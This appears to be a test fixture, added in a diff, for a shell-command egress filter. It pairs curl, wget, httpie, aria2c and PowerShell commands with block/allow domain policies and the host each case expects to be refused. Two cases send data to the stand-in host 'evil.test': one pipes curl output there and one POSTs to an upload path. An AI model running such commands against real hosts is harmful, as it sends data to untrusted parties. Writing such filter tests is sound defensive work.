@@ -1,0 +1,330 @@
+{
+  "policies": {
+    "blocklist": {
+      "enabled": true,
+      "mode": "blocklist",
+      "blockedDomains": ["facebook.com", "reddit.com", "evil.test"],
+      "allowedDomains": []
+    },
+    "allowlist": {
+      "enabled": true,
+      "mode": "allowlist",
+      "blockedDomains": [],
+      "allowedDomains": ["docs.rs"]
+    },
+    "disabled": {
+      "enabled": false,
+      "mode": "blocklist",
+      "blockedDomains": ["facebook.com", "reddit.com", "evil.test"],
+      "allowedDomains": []
+    }
+  },
+  "cases": [
+    {
+      "description": "a curl to a blocked domain with a scheme is refused",
+      "command": "curl https://www.facebook.com/profile",
+      "policy": "blocklist",
+      "blockedHost": "www.facebook.com"
+    },
+    {
+      "description": "a quoted url is refused",
+      "command": "curl 'https://www.facebook.com/x'",
+      "policy": "blocklist",
+      "blockedHost": "www.facebook.com"
+    },
+    {
+      "description": "a port does not hide a blocked host",
+      "command": "curl https://facebook.com:443/x",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "a scheme-less host is refused",
+      "command": "curl -sL facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "a wget to a scheme-less host and path is refused",
+      "command": "wget -q -O- reddit.com/r/rust",
+      "policy": "blocklist",
+      "blockedHost": "reddit.com"
+    },
+    {
+      "description": "a blocked host later in a pipeline is refused",
+      "command": "echo hi && curl https://example.com | curl -d @- evil.test",
+      "policy": "blocklist",
+      "blockedHost": "evil.test"
+    },
+    {
+      "description": "a blocked host with a scheme later in a chain is refused",
+      "command": "echo hi && curl -X POST https://api.evil.test/upload",
+      "policy": "blocklist",
+      "blockedHost": "api.evil.test"
+    },
+    {
+      "description": "a permitted host passes",
+      "command": "curl https://docs.rs/axum",
+      "policy": "blocklist",
+      "blockedHost": null
+    },
+    {
+      "description": "a file named like a domain is not a host",
+      "command": "cat facebook.com.txt",
+      "policy": "blocklist",
+      "blockedHost": null
+    },
+    {
+      "description": "a non-network command passes",
+      "command": "git log --oneline",
+      "policy": "blocklist",
+      "blockedHost": null
+    },
+    {
+      "description": "an output file named like a blocked domain is not a host",
+      "command": "curl -o facebook.com https://docs.rs",
+      "policy": "blocklist",
+      "blockedHost": null
+    },
+    {
+      "description": "a quoted header value naming a blocked domain is not a host",
+      "command": "curl -H 'Referer: https://facebook.com' https://docs.rs",
+      "policy": "blocklist",
+      "blockedHost": null
+    },
+    {
+      "description": "a quoted host header is not a host",
+      "command": "curl -H 'Host: facebook.com' https://docs.rs",
+      "policy": "blocklist",
+      "blockedHost": null
+    },
+    {
+      "description": "an allowlisted host passes",
+      "command": "curl https://docs.rs/axum",
+      "policy": "allowlist",
+      "blockedHost": null
+    },
+    {
+      "description": "an unlisted host is refused in allowlist mode",
+      "command": "curl https://example.com",
+      "policy": "allowlist",
+      "blockedHost": "example.com"
+    },
+    {
+      "description": "an unlisted scheme-less host is refused in allowlist mode",
+      "command": "curl example.com",
+      "policy": "allowlist",
+      "blockedHost": "example.com"
+    },
+    {
+      "description": "option values and data files are not hosts",
+      "command": "curl -o output.json --data-binary @body.json https://docs.rs",
+      "policy": "allowlist",
+      "blockedHost": null
+    },
+    {
+      "description": "a wget output document is not a host",
+      "command": "wget -O page.html https://docs.rs/axum",
+      "policy": "allowlist",
+      "blockedHost": null
+    },
+    {
+      "description": "localhost is never treated as the public web",
+      "command": "curl http://localhost:3000/health",
+      "policy": "allowlist",
+      "blockedHost": null
+    },
+    {
+      "description": "the loopback address is never treated as the public web",
+      "command": "curl http://127.0.0.1:8787/v1/models",
+      "policy": "allowlist",
+      "blockedHost": null
+    },
+    {
+      "description": "a .localhost name is never treated as the public web",
+      "command": "curl http://api.localhost/x",
+      "policy": "allowlist",
+      "blockedHost": null
+    },
+    {
+      "description": "a disabled policy refuses nothing",
+      "command": "curl facebook.com",
+      "policy": "disabled",
+      "blockedHost": null
+    },
+    {
+      "description": "an absent policy refuses nothing",
+      "command": "curl https://facebook.com",
+      "policy": null,
+      "blockedHost": null
+    },
+    {
+      "description": "curl -k takes no value, so the host after it is checked",
+      "command": "curl -k facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "curl -I takes no value, so the host after it is checked",
+      "command": "curl -I facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "curl -i takes no value, so the host after it is checked",
+      "command": "curl -i facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "curl -f takes no value, so the host after it is checked",
+      "command": "curl -f facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "curl -O takes no value, so the host after it is checked",
+      "command": "curl -O facebook.com/file.zip",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "curl -s and -S take no value, so the host after them is checked",
+      "command": "curl -s -S facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "an option value that looks like an option does not hide the host after it",
+      "command": "curl -o -o facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "an inline --url value is checked",
+      "command": "curl --url=https://facebook.com/x",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "a separate --url value is checked",
+      "command": "curl --url facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "a host after the end of options marker is checked",
+      "command": "curl -o out.html -- facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "a curl proxy host is checked as egress",
+      "command": "curl -x proxy.facebook.com:8080 https://docs.rs",
+      "policy": "blocklist",
+      "blockedHost": "proxy.facebook.com"
+    },
+    {
+      "description": "wget -c takes no value, so the host after it is checked",
+      "command": "wget -c facebook.com/file.iso",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "wget -E takes no value, so the host after it is checked",
+      "command": "wget -E facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "wget -b takes no value, so the host after it is checked",
+      "command": "wget -b facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "wget -d takes no value, so the host after it is checked",
+      "command": "wget -d facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "wget -H takes no value, so the host after it is checked",
+      "command": "wget -H facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "wget -F takes no value, so the host after it is checked",
+      "command": "wget -F facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "wget -K takes no value, so the host after it is checked",
+      "command": "wget -K facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "httpie -d takes no value, so the host after it is checked",
+      "command": "http -d facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "httpie -f takes no value, so the host after it is checked",
+      "command": "http -f POST facebook.com name=x",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "aria2c -c takes no value, so the host after it is checked",
+      "command": "aria2c -c facebook.com/file.iso",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "a PowerShell colon-joined -Uri value is checked",
+      "command": "iwr -Uri:https://facebook.com/x",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "a PowerShell -Uri value in any case is checked",
+      "command": "Invoke-WebRequest -URI facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "a PowerShell -OutFile value in any case is skipped and the host after it is checked",
+      "command": "Invoke-WebRequest -OUTFILE out.html facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    },
+    {
+      "description": "a PowerShell -OutFile value in any case is not a host",
+      "command": "iwr -outfile facebook.com https://docs.rs",
+      "policy": "blocklist",
+      "blockedHost": null
+    },
+    {
+      "description": "a curl config file named like a domain is not a host",
+      "command": "curl -K facebook.com https://docs.rs",
+      "policy": "blocklist",
+      "blockedHost": null
+    },
+    {
+      "description": "a wget input file named like a domain is not a host",
+      "command": "wget -i facebook.com https://docs.rs",
+      "policy": "blocklist",
+      "blockedHost": null
+    },
+    {
+      "description": "an upper-case Windows executable name is still a network command",
+      "command": "CURL.EXE -k facebook.com",
+      "policy": "blocklist",
+      "blockedHost": "facebook.com"
+    }
+  ]
+}
